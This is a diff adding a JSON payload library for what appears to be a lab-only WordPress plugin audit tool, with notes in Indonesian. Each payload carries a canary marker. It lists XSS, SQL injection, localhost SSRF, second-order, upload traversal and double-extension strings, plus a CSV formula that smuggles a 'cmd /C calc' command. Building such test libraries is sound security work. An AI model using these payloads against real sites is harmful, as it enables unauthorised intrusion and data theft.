@@ -1,0 +1,72 @@
+{
+  "_notes": "Pustaka payload/canary lab-aman wp-audit (LAB-ONLY, dummy data). Tiap entri: kelas serangan, canary_prefix (awalan marker yang dicari di respons/jalur baca), dan payloads (string uji). Semua payload memakai canary pola WP-AUDIT-CANARY-XXXX supaya bukti kebocoran/eksekusi bisa dikenali tanpa keraguan — preseden pola PRIVATE-CANARY-789 dari audit Duplicate Post W1. Payload BUKAN destruktif: tidak ada DROP/DELETE/UPDATE, tidak ada penghapusan file, tidak ada eksekusi perintah; string formula CSV dan tag <script> hanya DITULIS/DISIMPAN sebagai data lab dan dibuktikan tertulis mentah di jalur baca — tidak pernah dieksekusi oleh tool ini sendiri. SSRF hanya mengarah ke listener lab-lokal (wpaudit/collaborator.py) atau port tertutup localhost; jangan arahkan ke metadata cloud sungguhan. Pakai canary yang UNIK per audit (tambah suffix) supaya tidak tertukar antar temuan.",
+  "canaries": [
+    {
+      "canary_prefix": "WP-AUDIT-CANARY-XSS",
+      "class": "stored-xss",
+      "note": "Bukti: payload muncul MENTAH (tidak ter-escape) di HTML halaman korban. Simpan lewat field peran rendah (display_name, judul, komentar, meta), baca di jalur render-nya.",
+      "payloads": [
+        "<script>alert('WP-AUDIT-CANARY-XSS')</script>",
+        "<img src=x onerror=alert('WP-AUDIT-CANARY-XSS')>",
+        "\"><svg onload=alert('WP-AUDIT-CANARY-XSS')>",
+        "WP-AUDIT-CANARY-XSS\"><script>alert(1)</script>"
+      ]
+    },
+    {
+      "canary_prefix": "WP-AUDIT-CANARY-SQLI",
+      "class": "sqli",
+      "note": "Bukti: error SQL di respons, perbedaan boolean (true/false), atau jeda ~1 detik (SLEEP(1) saja, lab-only). Tanpa DROP/DELETE/UPDATE — hanya baca/perbandingan.",
+      "payloads": [
+        "' AND 'WP-AUDIT-CANARY-SQLI'='WP-AUDIT-CANARY-SQLI",
+        "1' OR '1'='1' -- WP-AUDIT-CANARY-SQLI",
+        "' AND (SELECT 1)=1 -- WP-AUDIT-CANARY-SQLI",
+        "' AND SLEEP(1) -- WP-AUDIT-CANARY-SQLI"
+      ]
+    },
+    {
+      "canary_prefix": "WP-AUDIT-CANARY-SSRF",
+      "class": "ssrf",
+      "note": "Bukti: HIT di listener collaborator lab-lokal berisi path WP-AUDIT-CANARY-SSRF ({collaborator_url} diisi engine dari wpaudit/collaborator.py). Port 9 tertutup dan 127.0.0.1:8080 adalah lab sendiri — tidak ada target eksternal. Jangan arahkan ke metadata cloud sungguhan.",
+      "payloads": [
+        "{collaborator_url}/WP-AUDIT-CANARY-SSRF",
+        "http://127.0.0.1:9/WP-AUDIT-CANARY-SSRF",
+        "http://localhost:9/WP-AUDIT-CANARY-SSRF",
+        "http://127.0.0.1:8080/WP-AUDIT-CANARY-SSRF"
+      ]
+    },
+    {
+      "canary_prefix": "WP-AUDIT-CANARY-SECOND-ORDER",
+      "class": "second-order",
+      "note": "Bukti: canary yang DISIMPAN lewat write sink muncul mentah di jalur BACA lain (diff/preview, breadcrumb, email, export, admin list). Preseden: PRIVATE-CANARY-789 (Duplicate Post W1) dan display_name berisi shortcode (All in One SEO). Chain kandidat dari wpaudit/second_order.py.",
+      "payloads": [
+        "WP-AUDIT-CANARY-SECOND-ORDER",
+        "WP-AUDIT-CANARY-SECOND-ORDER<script>alert(document.domain)</script>",
+        "WP-AUDIT-CANARY-SECOND-ORDER [gallery ids=\"1\"]",
+        "WP-AUDIT-CANARY-SECOND-ORDER\"><img src=x onerror=alert(1)>"
+      ]
+    },
+    {
+      "canary_prefix": "WP-AUDIT-CANARY-CSV",
+      "class": "csv-injection",
+      "note": "Bukti: sel CSV hasil export berisi formula mentah (tanpa tab/apostrof di depan). String formula HANYA ditulis sebagai data lab — tidak pernah dieksekusi oleh tool; eksekusi hanya terjadi bila korban membuka CSV di spreadsheet, jadi bukti cukup sampai 'tertulis mentah di sel'.",
+      "payloads": [
+        "=WP-AUDIT-CANARY-CSV",
+        "=2+5+cmd|' /C calc|'!A0 WP-AUDIT-CANARY-CSV",
+        "+WP-AUDIT-CANARY-CSV",
+        "@SUM(1+1) WP-AUDIT-CANARY-CSV"
+      ]
+    },
+    {
+      "canary_prefix": "WP-AUDIT-CANARY-UPLOAD",
+      "class": "file-upload",
+      "note": "Nama file / isi marker untuk uji upload: ekstensi ganda (.php.jpg), SVG berisi event handler (hanya string, dibuktikan tampil mentah saat dibuka), entri ZIP berisi traversal ../, dan file .phar (diuji apakah path-nya mencapai fungsi filesystem). Tanpa file executable sungguhan — marker saja.",
+      "payloads": [
+        "WP-AUDIT-CANARY-UPLOAD.php.jpg",
+        "WP-AUDIT-CANARY-UPLOAD.svg",
+        "<svg onload=alert('WP-AUDIT-CANARY-UPLOAD')></svg>",
+        "../WP-AUDIT-CANARY-UPLOAD.txt",
+        "WP-AUDIT-CANARY-UPLOAD.phar"
+      ]
+    }
+  ]
+}
